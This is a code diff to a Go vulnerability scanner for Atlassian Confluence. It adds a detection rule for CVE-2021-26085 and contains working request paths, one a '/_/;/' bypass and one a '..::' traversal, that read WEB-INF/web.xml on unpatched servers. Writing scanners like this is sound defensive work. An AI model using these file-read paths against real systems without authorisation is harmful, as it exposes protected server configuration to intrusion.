@@ -24,6 +24,7 @@ const (
 	ruleConfluenceWidget   = "app.confluence.cve-2021-26084"
 	ruleConfluenceMacro    = "app.confluence.cve-2019-3396"
 	ruleConfluenceResource = "app.confluence.cve-2026-21589"
+	ruleConfluenceFileRead = "app.confluence.cve-2021-26085"
 	// confluenceWebResource climbs out of a web resource's folder (CVE-2026-21589).
 	confluenceWebResource = "/s/1/_/download/resources/com.atlassian.confluence.plugins.dashboard-actions/images/..::..::..::..::..::..::..::..::WEB-INF::web.xml"
 )
@@ -63,6 +64,9 @@ var confluenceFixes = []struct {
 // path with '::' for '/' climbs out of its folder; WEB-INF/web.xml served
 // that way is the finding (certain).
 //
+// CVE-2021-26085 (before 7.4.10 and 7.12.3): /s/<x>/_/;/WEB-INF/ reaches
+// files under WEB-INF, as in Jira's CVE-2021-26086 (certain).
+//
 // From the version its pages' meta tag shows (firm, each proof does harm
 // or isn't needed): CVE-2023-22515, CVE-2023-22518, CVE-2022-26134,
 // CVE-2021-26084 and CVE-2019-3396.
@@ -80,7 +84,7 @@ func (Confluence) Meta() engine.Meta {
 		Intrusiveness: engine.Safe,
 		Tags:          []string{"apps", "confluence", "atlassian", "java", "ognl", "rce"},
 		Rules: []string{ruleConfluenceTemplate, ruleConfluenceSetup, ruleConfluenceRestore, ruleConfluenceOGNLURI,
-			ruleConfluenceWidget, ruleConfluenceMacro, ruleConfluenceResource},
+			ruleConfluenceWidget, ruleConfluenceMacro, ruleConfluenceResource, ruleConfluenceFileRead},
 	}
 }
 
@@ -96,6 +100,9 @@ func (Confluence) Run(ctx context.Context, env *engine.Env) error {
 	confluenceTemplate(ctx, env)
 	atlassianRead(ctx, env, atlassianFile{rule: ruleConfluenceResource, raw: confluenceWebResource, direct: "/WEB-INF/web.xml",
 		marker: "<display-name>Confluence</display-name>", name: "WEB-INF/web.xml (Confluence)"}, webResourceHow)
+	atlassianRead(ctx, env, atlassianFile{rule: ruleConfluenceFileRead, raw: "/s/" + strings.ToLower(inject.Token(8)) + "/_/;/WEB-INF/web.xml",
+		direct: "/WEB-INF/web.xml", marker: "<display-name>Confluence</display-name>", name: "WEB-INF/web.xml (Confluence)"},
+		"through /s/…/_/;/ (CVE-2021-26085)")
 	v, ok := versions.ParseVersion(string(m[1]))
 	if !ok {
 		return nil
